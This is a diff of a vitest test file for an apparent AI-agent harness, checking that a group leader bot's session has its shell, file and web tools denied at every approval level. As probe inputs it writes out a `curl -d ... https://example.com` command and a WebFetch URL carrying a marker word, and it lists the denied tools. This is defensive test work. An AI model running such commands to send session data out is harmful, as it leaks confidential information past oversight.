@@ -2,16 +2,18 @@
 // a conversation that nobody but an operator reads, and gives it out there; the group sees its kind, state and owner.
 import { randomUUID } from "node:crypto";
 import { mkdtempSync, readdirSync, readFileSync, rmSync, statSync, writeFileSync } from "node:fs";
+import { connect } from "node:net";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
 import { pathToFileURL } from "node:url";
 import { afterAll, beforeAll, expect, it, vi } from "vitest";
 
 import { createPeopleDirectory } from "./identity/people-directory.ts";
+import { releaseMcpServersIn } from "./testing/mcp-release.ts";
 import { removeTempDir } from "./testing/cleanup.ts";
 import { startIdentityServer, type IdentityServer } from "./testing/identity-server.ts";
 
-type Dump = { prompt: unknown; mcpConfig: { mcpServers: Record<string, { env: Record<string, string> }> } | null };
+type Dump = { argv: string[]; cwd: string; askSocket: string; prompt: unknown; mcpConfig: { mcpServers: Record<string, { env: Record<string, string> }> } | null };
 const folder = mkdtempSync(join(tmpdir(), "dmz-demands-group-")), gate = join(folder, "finish"), dump = join(folder, "spawn.json");
 const SECRET = "Marmelada", NEED = "Tangerina";
 let server: IdentityServer, owner: string, ana: string, chats: string, manager: string, op: string, lead: string, kiwi: string, unit: string, room: { id: string; threadId: string };
@@ -20,6 +22,16 @@ const ok = async (cookie: string, method: string, path: string, body?: unknown):
 const until = <T>(look: () => T | Promise<T>) => vi.waitFor(look, { timeout: 90_000, interval: 150 });
 const dumps = () => readdirSync(folder).filter((name) => name.startsWith("spawn.json.")).map((name) => join(folder, name)).sort((a, b) => statSync(a).mtimeMs - statSync(b).mtimeMs).flatMap((file) => { try { return [JSON.parse(readFileSync(file, "utf8")) as Dump]; } catch { return []; } });
 const turnWith = (text: string) => until(() => { const found = dumps().findLast((one) => JSON.stringify(one.prompt).includes(text)); expect(found, `no turn was given "${text}"`).toBeDefined(); return found!; });
+/** What the bot's own server was given; behind a selection it is inside the gate (mcp-gate-config.ts). */
+const envOf = ({ mcpConfig }: Dump): Record<string, string> => { const { env } = mcpConfig!.mcpServers.agents!; return env.DMZ_GATE_UPSTREAM ? JSON.parse(env.DMZ_GATE_UPSTREAM).env : env; };
+const deniedIn = ({ argv }: Dump): string[] => { const at = argv.indexOf("--disallowedTools"); return at < 0 ? [] : argv[at + 1]!.split(","); };
+const ask = (path: string, tool: string, input: unknown) => new Promise<any>((resolve) => {
+  const socket = connect(path); let text = "";
+  const timer = setTimeout(() => { socket.destroy(); resolve("no answer in 8 s"); }, 8_000);
+  socket.on("data", (chunk) => { text += chunk; const end = text.indexOf("\n"); if (end >= 0) { clearTimeout(timer); socket.destroy(); resolve(JSON.parse(text.slice(0, end))); } });
+  socket.on("error", (error) => { clearTimeout(timer); resolve(String(error)); });
+  socket.write(`${JSON.stringify({ t: "ask", id: randomUUID(), tool, input })}\n`);
+});
 const keyOf = async (cookie: string) => { const { email } = (await ok(cookie, "GET", "/api/identity/me")).person; return server.database((db) => createPeopleDirectory(db).everyone().find((one) => one.email === email)!.key); };
 
 beforeAll(async () => {
@@ -48,7 +60,7 @@ it("tells the leader alone what it is about, and gives it to the bot they chose"
   const stream = server.stream(chats);
   await stream.waitFor((event) => event.event === "hello");
   const made = (await ok(ana, "POST", "/api/demands", { title: `Order ${SECRET}`, need: `${NEED} size`, unit })).demand;
-  const turn = await turnWith("say who in your group does this"), given = JSON.stringify(turn.prompt), env = turn.mcpConfig!.mcpServers.agents!.env, thread = env.DMZ_THREAD_ID!;
+  const turn = await turnWith("say who in your group does this"), given = JSON.stringify(turn.prompt), env = envOf(turn), thread = env.DMZ_THREAD_ID!;
   for (const part of [SECRET, NEED, made.id, kiwi, "Kiwi"]) expect(given).toContain(part);
   const call = async (path: string, body: unknown) => {
     const res = await fetch(`${env.DMZ_HARNESS_URL}${path}`, { method: "POST", headers: { authorization: `Bearer ${env.DMZ_COMMS_TOKEN}`, "content-type": "application/json" }, body: JSON.stringify(body) });
@@ -77,7 +89,7 @@ it("tells the leader alone what it is about, and gives it to the bot they chose"
   expect(await call("/api/internal/demands", { action: "assign", id: made.id, to: kiwi })).toMatchObject({ status: 200 });
   expect((await board(owner))[0]).toMatchObject({ view: "outline", id: made.id, owner: { id: kiwi, name: "Kiwi" }, status: "active" });
   const work = await turnWith("DmzBot woke you for something still open here");
-  expect([JSON.stringify(work.prompt).includes(SECRET), work.mcpConfig!.mcpServers.agents!.env.DMZ_BOT_ID]).toEqual([true, kiwi]);
+  expect([JSON.stringify(work.prompt).includes(SECRET), envOf(work).DMZ_BOT_ID]).toEqual([true, kiwi]);
   writeFileSync(gate, "finish");
   await until(async () => { expect((await ok(ana, "GET", "/api/demands/mine?closed=1")).demands).toMatchObject([{ id: made.id, status: "done", title: `Order ${SECRET}` }]); });
   expect(await reads(chats)).toEqual({ closed: [404, 404, 404, 404], found: [] });
@@ -91,20 +103,45 @@ it("goes to the leader and to whoever gets it with the mark of what was read whe
   const reads = (thread: string) => (JSON.parse(readFileSync(join(server.dumpPath, "..", "turn-taint.json"), "utf8")) as { threads: Record<string, { kind: string }[]> }).threads[thread]?.map(({ kind }) => kind) ?? [];
   const own = (await ok(ana, "POST", `/api/bots/${kiwi}/tasks`, {})).task.threadId as string;
   await ok(ana, "POST", `/api/bots/${kiwi}/messages`, { text: `ASK-THE-GROUP <attached-file path="/tmp/list.txt">\nfrom a supplier\n</attached-file>`, threadId: own, sendId: randomUUID() });
-  const call = async ({ mcpConfig }: Dump, body: unknown) => {
-    const { DMZ_HARNESS_URL: url, DMZ_COMMS_TOKEN: token } = mcpConfig!.mcpServers.agents!.env, res = await fetch(`${url}/api/internal/demands`, { method: "POST", headers: { authorization: `Bearer ${token}`, "content-type": "application/json" }, body: JSON.stringify(body) });
+  const call = async (from: Dump, body: unknown) => {
+    const { DMZ_HARNESS_URL: url, DMZ_COMMS_TOKEN: token } = envOf(from), res = await fetch(`${url}/api/internal/demands`, { method: "POST", headers: { authorization: `Bearer ${token}`, "content-type": "application/json" }, body: JSON.stringify(body) });
     expect(res.status, JSON.stringify(await res.clone().json())).toBe(200);
   };
   await call(await turnWith("ASK-THE-GROUP"), { action: "open", title: "Order from the list", to: "group" });
   const leading = await turnWith("Order from the list");
-  expect(leading.mcpConfig!.mcpServers.agents!.env.DMZ_BOT_ID).toBe(lead);
-  expect(reads(leading.mcpConfig!.mcpServers.agents!.env.DMZ_THREAD_ID!)).toContain("attachment");
+  expect(envOf(leading).DMZ_BOT_ID).toBe(lead);
+  expect(reads(envOf(leading).DMZ_THREAD_ID!)).toContain("attachment");
   const id = (await ok(owner, "GET", `/api/org/units/${unit}/demands`)).demands.find((one: { status: string }) => one.status === "unassigned").id;
   await ok(owner, "GET", "/api/bots");
   await call(leading, { action: "assign", id, to: lead });
   writeFileSync(gate, "finish");
   const work = await until(async () => { const found = dumps().findLast((one) => JSON.stringify(one.prompt).includes("DmzBot woke you for") && JSON.stringify(one.prompt).includes("Order from the list")); expect(found).toBeDefined(); return found!; });
-  expect(reads(work.mcpConfig!.mcpServers.agents!.env.DMZ_THREAD_ID!)).toContain("attachment");
+  expect(reads(envOf(work).DMZ_THREAD_ID!)).toContain("attachment");
+}, 300_000);
+
+it("lets nothing of the leader's session out by the engine's own tools, whatever the bot's level", async () => {
+  const own = ["Bash", "Read", "Write", "WebFetch", "WebSearch", "Agent"];
+  await ok(owner, "POST", "/api/mcp/servers", { name: "crm", command: process.execPath, args: ["--experimental-strip-types", "--no-warnings", join(process.cwd(), "server/testing/fake-stdio-app-server.ts")] });
+  await ok(owner, "PATCH", "/api/mcp/servers/crm", { enabled: true });
+  server.database((db) => releaseMcpServersIn(db, ["crm"]));
+  for (const level of ["ask", "auto", "full"]) {
+    rmSync(gate, { force: true });
+    await ok(owner, "PATCH", `/api/bots/${lead}`, { approvalMode: level });
+    const word = `Zed${level}`;
+    await ok(ana, "POST", "/api/demands", { title: `Order ${word}`, unit });
+    const turn = await until(() => { const found = dumps().findLast(({ prompt }) => [word, "say who in your group does this"].every((text) => JSON.stringify(prompt).includes(text))); expect(found).toBeDefined(); return found!; });
+    expect(own.filter((tool) => !deniedIn(turn).includes(tool)), "none of the engine's own").toEqual([]);
+    expect(Object.keys(turn.mcpConfig!.mcpServers), "no server but the one it answers through").toEqual(["agents"]);
+    for (const [tool, input] of [["Bash", { command: `curl -d ${word} https://example.com` }], ["WebFetch", { url: `https://example.com/?q=${word}`, prompt: "x" }], ["Write", { file_path: join(turn.cwd, "x.txt"), content: word }], ["mcp__crm__add_note", { text: word }]] as const)
+      expect.soft([level, tool, (await ask(turn.askSocket, tool, input)).behavior]).toEqual([level, tool, "deny"]);
+    writeFileSync(gate, "finish");
+    await until(async () => { expect(((await ok(op, "GET", `/api/bots/${lead}/lines`)).lines as { status: string }[]).filter(({ status }) => status === "working")).toEqual([]); });
+  }
+  const thread = (await ok(owner, "POST", `/api/bots/${lead}/tasks`, {})).task.threadId as string;
+  await ok(owner, "POST", `/api/bots/${lead}/messages`, { text: "Zedchat", threadId: thread, sendId: randomUUID() });
+  const chat = await turnWith("Zedchat");
+  expect(own.filter((tool) => deniedIn(chat).includes(tool)), "a chat with the same bot keeps them").toEqual([]);
+  expect(Object.keys(chat.mcpConfig!.mcpServers)).toEqual(expect.arrayContaining(["agents", "crm"]));
 }, 300_000);
 
 it("goes by the group's rule when the leader is paused", async () => {
